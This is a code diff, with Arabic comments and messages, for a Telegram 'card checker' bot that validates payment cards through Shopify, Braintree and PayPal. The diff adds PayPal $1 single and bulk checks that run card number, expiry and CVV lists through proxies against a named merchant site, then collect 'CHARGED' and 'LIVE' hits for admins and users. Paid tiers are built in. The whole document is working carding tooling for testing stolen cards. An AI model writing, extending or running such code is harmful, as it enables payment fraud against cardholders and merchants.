@@ -1,4 +1,4 @@
-"""بوت فحص بطاقات Shopify + Braintree — نسخة احترافية نهائية.
+"""بوت فحص بطاقات Shopify + Braintree + PayPal — نسخة احترافية نهائية.
 - فحص متوازي للمستخدمين المتعددين
 - المجاني: 20 ثانية بين كل فحص
 - المدفوع: بلا مهلة
@@ -21,6 +21,7 @@ from werkzeug.serving import make_server
 import admin_panel as ADM
 import braintree_engine as BE
 import db as DB
+import paypal_engine as PPE
 import px as PX
 import scraper as SCRAPER
 import store_finder as SF
@@ -45,6 +46,7 @@ SEM = asyncio.Semaphore(CONC)
 STATE, LAST, BUSY = {}, {}, set()
 CHECKER = ShopifyChecker()
 BRAINTREE = BE.BraintreeChecker()
+PAYPAL = PPE.PayPalChecker()
 
 STORE_FINDER_TASK = None
 
@@ -97,8 +99,10 @@ def kb_main(uid=None):
     buttons = [
         [InlineKeyboardButton("🔎 Shopify", callback_data="s_charge"),
          InlineKeyboardButton("💳 Braintree $1", callback_data="s_braintree")],
-        [InlineKeyboardButton("📄 Shopify ملف", callback_data="m_charge"),
-         InlineKeyboardButton("🗂 Braintree ملف", callback_data="m_braintree")],
+        [InlineKeyboardButton("💰 PayPal $1", callback_data="s_paypal"),
+         InlineKeyboardButton("📄 Shopify ملف", callback_data="m_charge")],
+        [InlineKeyboardButton("🗂 Braintree ملف", callback_data="m_braintree"),
+         InlineKeyboardButton("💳 PayPal ملف", callback_data="m_paypal")],
         [InlineKeyboardButton("⚡ Shopify سريع", callback_data="s_auth"),
          InlineKeyboardButton("🗂 Shopify سريع ملف", callback_data="m_auth")],
         [InlineKeyboardButton("🌐 البروكسيات", callback_data="px"),
@@ -130,8 +134,10 @@ WELCOME = (
     f"<i>{CREDIT}</i>\n\n"
     "🔎 <b>/chk</b> — Shopify بطاقة\n"
     "💳 <b>/st</b> — Braintree $1 بطاقة\n"
+    "💰 <b>/pp</b> — PayPal $1 بطاقة\n"
     "📄 <b>/mchk</b> — Shopify ملف\n"
     "🗂 <b>/mst</b> — Braintree ملف\n"
+    "💳 <b>/mpp</b> — PayPal ملف\n"
     "🌐 <b>/proxy</b> — إدارة البروكسيات\n"
     "🔑 <b>/redeem</b> — تفعيل مفتاح\n\n"
     f"🎁 المجاني: <b>{DB.FREE_DAILY}</b>/يوم · المدفوع: <b>{DB.PRO_DAILY}</b>"
@@ -300,6 +306,10 @@ async def send_3ds(bot, tg_id, r):
 
 async def push_hit(bot, user_tg, r):
     status = r.get("status")
+    # ✅ تحقق: لا ترسل CHARGED إذا message فيه declined
+    msg_lower = (r.get("message") or "").lower()
+    if status == "CHARGED" and "declin" in msg_lower:
+        return  # تجاهل — تناقض
     if status == "CHARGED":
         for a in ADMINS:
             await send_charged(bot, a, r)
@@ -747,6 +757,196 @@ async def run_bulk_braintree(update, u, raw, proxy_url):
             caption=f"✅ {len(hits)} صابة Braintree — {CREDIT}")
 
 
+# ---------------- PayPal single/bulk ----------------
+async def run_single_paypal(update, u, card, proxy_url):
+    if not await gate(update, u, 1):
+        return
+    BUSY.add(u["tg_id"])
+    try:
+        p = PPE.parse_card(card)
+        if not p:
+            return await update.message.reply_text("❌ صيغة البطاقة غير صالحة.")
+
+        if not proxy_url:
+            rows = DB.proxies_of(u["tg_id"])
+            if rows:
+                px = PX.POOL.next(u["tg_id"], rows)
+                proxy_url = px["url"] if px else None
+
+        m = await update.message.reply_text(
+            f"💰 <b>PayPal $1</b>\n"
+            f"💳 <code>{html.escape(mask(card))}</code>\n"
+            f"⏱ جاري الفحص...",
+            parse_mode=ParseMode.HTML)
+
+        async def progress_updater():
+            secs = 0
+            while True:
+                await asyncio.sleep(15)
+                secs += 15
+                try:
+                    await m.edit_text(
+                        f"💰 <b>PayPal $1</b>\n"
+                        f"💳 <code>{html.escape(mask(card))}</code>\n"
+                        f"⏱ {secs}s...",
+                        parse_mode=ParseMode.HTML)
+                except Exception:
+                    pass
+
+        prog_task = asyncio.create_task(progress_updater())
+        try:
+            r = await PAYPAL.check(p["cc"], p["mm"], p["yy"], p["cvv"],
+                                   proxy=proxy_url, log=log.info)
+        finally:
+            prog_task.cancel()
+            try:
+                await prog_task
+            except asyncio.CancelledError:
+                pass
+
+        DB.add_usage(u["tg_id"], 1)
+        await m.edit_text(rtext(r) + "\n\n" + quota_line(DB.get_user(u['tg_id'])),
+                          parse_mode=ParseMode.HTML,
+                          reply_markup=kb_main(u["tg_id"]),
+                          disable_web_page_preview=True)
+        await push_hit(update.get_bot(), u["tg_id"], r)
+    finally:
+        BUSY.discard(u["tg_id"])
+
+
+async def run_bulk_paypal(update, u, raw, proxy_url):
+    lines = [l.strip() for l in raw.replace("\r", "").splitlines() if l.strip()]
+    cards, seen, bad = [], set(), 0
+    for l in lines:
+        p = PPE.parse_card(l)
+        if not p:
+            bad += 1
+            continue
+        if p["cc"] in seen:
+            continue
+        seen.add(p["cc"])
+        cards.append(p)
+    if not cards:
+        return await update.message.reply_text("❌ لا بطاقات صالحة.")
+
+    allowed = await gate(update, u, len(cards))
+    if not allowed:
+        return
+    note = ""
+    if allowed < len(cards):
+        note = f"\n⚠️ الكوتا تسمح بـ{allowed} فقط."
+        cards = cards[:allowed]
+    if len(cards) > MAX_CARDS:
+        cards = cards[:MAX_CARDS]
+        note += f"\n⚠️ الحد {MAX_CARDS}."
+
+    tg = u["tg_id"]
+    bot = update.get_bot()
+    BUSY.add(tg)
+    total = len(cards)
+
+    msg = await update.message.reply_text(
+        f"💰 <b>PayPal $1 — {total} بطاقة</b>\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"⏱ بانتظار أول نتيجة...{note}",
+        parse_mode=ParseMode.HTML)
+
+    res, done, last, t0 = [], 0, 0.0, time.time()
+
+    async def one(c):
+        try:
+            return await asyncio.wait_for(
+                PAYPAL.check(c["cc"], c["mm"], c["yy"], c["cvv"],
+                             proxy=proxy_url, log=log.info), 150)
+        except asyncio.TimeoutError:
+            return {"status": "ERROR", "message": "مهلة", "card": mask(c["cc"]),
+                    "elapsed": 150, "proxy": proxy_url or "direct",
+                    "site": "scienceforthechurch.org"}
+        except Exception as e:
+            return {"status": "ERROR", "message": f"{type(e).__name__}",
+                    "card": mask(c["cc"]), "elapsed": 0,
+                    "proxy": proxy_url or "direct",
+                    "site": "scienceforthechurch.org"}
+
+    tasks = [asyncio.create_task(one(c)) for c in cards]
+    try:
+        for f in asyncio.as_completed(tasks):
+            r = await f
+            res.append(r)
+            done += 1
+            DB.add_usage(tg, 1)
+
+            if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS"):
+                await push_hit(bot, tg, r)
+
+            now = time.time()
+            if (now - last >= 4 and done < total) or done == total:
+                last = now
+                c = {}
+                for x in res:
+                    c[x["status"]] = c.get(x["status"], 0) + 1
+                pct = int(done / total * 100) if total else 0
+                elapsed = now - t0
+                speed = done / elapsed if elapsed > 0 else 0
+                eta = int((total - done) / speed) if speed > 0 else 0
+
+                board = (
+                    f"💰 <b>PayPal $1</b> — {done}/{total}\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"{progress_bar(done, total)} {pct}%\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"✅ CHARGED   · {c.get('CHARGED', 0)}\n"
+                    f"⚡ APPROVED  · {c.get('APPROVED', 0) + c.get('LIVE', 0)}\n"
+                    f"🔐 3DS       · {c.get('3DS', 0)}\n"
+                    f"❌ DECLINED  · {c.get('DECLINED', 0)}\n"
+                    f"🛠 ERROR     · {c.get('ERROR', 0)}\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"⚡ {speed:.1f}/s · ⏱ متبقي ~{eta}s\n"
+                    f"🕐 {int(elapsed)}s / {total} بطاقة"
+                )
+                try:
+                    await msg.edit_text(board, parse_mode=ParseMode.HTML)
+                except Exception:
+                    pass
+
+            if now - t0 > BULK_TIMEOUT:
+                for t in tasks:
+                    t.cancel()
+                break
+    finally:
+        BUSY.discard(tg)
+
+    hits = [r for r in res if r["status"] in ("CHARGED", "APPROVED", "LIVE", "3DS")]
+    c = {}
+    err_reasons = {}
+    for x in res:
+        c[x["status"]] = c.get(x["status"], 0) + 1
+        if x["status"] == "ERROR":
+            reason = (x.get("message") or "?")[:40]
+            err_reasons[reason] = err_reasons.get(reason, 0) + 1
+    summary = f"<b>💰 PayPal — خلاصة</b> — {total}\n" + " · ".join(
+        f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
+    if bad:
+        summary += f"\nسطور خربانة: {bad}"
+    if err_reasons:
+        summary += "\n\n❌ <b>أسباب الفشل:</b>\n"
+        for reason, cnt in sorted(err_reasons.items(), key=lambda x: -x[1])[:5]:
+            summary += f"  • {html.escape(reason)}: <b>{cnt}</b>\n"
+    await msg.edit_text(summary, parse_mode=ParseMode.HTML,
+                        reply_markup=kb_main(tg))
+
+    stamp = time.strftime("%Y%m%d-%H%M%S")
+    if hits:
+        body = "\n".join(
+            f"{r['card']}|{r['status']}|{r.get('message') or '-'}"
+            for r in hits
+        )
+        await update.message.reply_document(
+            document=io.BytesIO(body.encode()),
+            filename=f"paypal_hits_{stamp}.txt",
+            caption=f"✅ {len(hits)} صابة PayPal — {CREDIT}")
+
+
 # ---------------- commands ----------------
 async def chk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     u = DB.sync_user(update.effective_user)
@@ -798,6 +998,34 @@ async def st_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 async def mst_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     u = DB.sync_user(update.effective_user)
     st = {"step": "braintree_file"}
+    if ctx.args:
+        st["proxy"] = ctx.args[0]
+        STATE[u["tg_id"]] = st
+        return await update.message.reply_text("📄 أرسل ملف .txt",
+                                               reply_markup=kb_cancel())
+    STATE[u["tg_id"]] = st
+    await update.message.reply_text(
+        "📄 أرسل ملف .txt\n(اختياري: مرر بروكسي كأول وسيط)",
+        reply_markup=kb_cancel())
+
+
+async def pp_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    u = DB.sync_user(update.effective_user)
+    a = ctx.args
+    if len(a) >= 1:
+        card = a[0]
+        proxy = a[1] if len(a) > 1 else None
+        return await run_single_paypal(update, u, card, proxy)
+    STATE[u["tg_id"]] = {"step": "paypal_card"}
+    await update.message.reply_text(
+        "💰 أرسل البطاقة (اختياري: بروكسي بعد مسافة)\n"
+        "مثال: <code>5143...|04|30|340</code>",
+        parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
+
+
+async def mpp_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    u = DB.sync_user(update.effective_user)
+    st = {"step": "paypal_file"}
     if ctx.args:
         st["proxy"] = ctx.args[0]
         STATE[u["tg_id"]] = st
@@ -875,6 +1103,16 @@ async def on_button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         return await q.edit_message_text(
             "📄 أرسل ملف .txt:",
             reply_markup=kb_cancel())
+    if d == "s_paypal":
+        STATE[tg] = {"step": "paypal_card"}
+        return await q.edit_message_text(
+            "💰 أرسل البطاقة (اختياري: بروكسي بعد مسافة):",
+            reply_markup=kb_cancel())
+    if d == "m_paypal":
+        STATE[tg] = {"step": "paypal_file"}
+        return await q.edit_message_text(
+            "📄 أرسل ملف .txt:",
+            reply_markup=kb_cancel())
 
 
 async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -899,13 +1137,20 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         proxy = parts[1] if len(parts) > 1 else None
         return await run_single_braintree(update, u, card, proxy)
 
+    if st and st["step"] == "paypal_card":
+        STATE.pop(tg, None)
+        parts = t.split(None, 1)
+        card = parts[0]
+        proxy = parts[1] if len(parts) > 1 else None
+        return await run_single_paypal(update, u, card, proxy)
+
     if not st:
         if "." in t and " " not in t:
             STATE[tg] = {"step": "card", "mode": "charge", "bulk": False, "site": t}
             return await update.message.reply_text(f"💳 أرسل البطاقة\n🌐 {html.escape(t)}",
                                                    parse_mode=ParseMode.HTML,
                                                    reply_markup=kb_cancel())
-        return await update.message.reply_text("استخدم /chk أو /st أو /mchk أو /mst أو /proxy.",
+        return await update.message.reply_text("استخدم /chk أو /st أو /pp أو /mchk أو /mst أو /mpp أو /proxy.",
                                                reply_markup=kb_main(tg))
 
     if st["step"] == "site":
@@ -932,8 +1177,8 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     st = STATE.get(tg)
     if tg in BUSY:
         return await update.message.reply_text("⏳ مشغول.")
-    if not st or st["step"] not in ("file", "braintree_file"):
-        return await update.message.reply_text("ابدأ من /mchk أو /mst.")
+    if not st or st["step"] not in ("file", "braintree_file", "paypal_file"):
+        return await update.message.reply_text("ابدأ من /mchk أو /mst أو /mpp.")
     if not (doc.file_name or "").lower().endswith((".txt", ".csv")):
         return await update.message.reply_text("❌ ملف .txt فقط")
     if doc.file_size and doc.file_size > 5 * 1024 * 1024:
@@ -945,6 +1190,9 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
     if st["step"] == "braintree_file":
         return await run_bulk_braintree(update, u, raw, proxy)
+
+    if st["step"] == "paypal_file":
+        return await run_bulk_paypal(update, u, raw, proxy)
 
     await run_bulk(update, u, st["site"], raw, st["mode"])
 
@@ -1151,6 +1399,7 @@ def main():
     for name, fn in [
         ("start", start), ("chk", chk_cmd), ("mchk", mchk_cmd),
         ("st", st_cmd), ("mst", mst_cmd),
+        ("pp", pp_cmd), ("mpp", mpp_cmd),
         ("redeem", redeem_cmd), ("me", me), ("proxy", proxy_cmd),
         ("channel", channel), ("ping", ping), ("cancel", cancel),
         ("admin", admin), ("panel", admin),
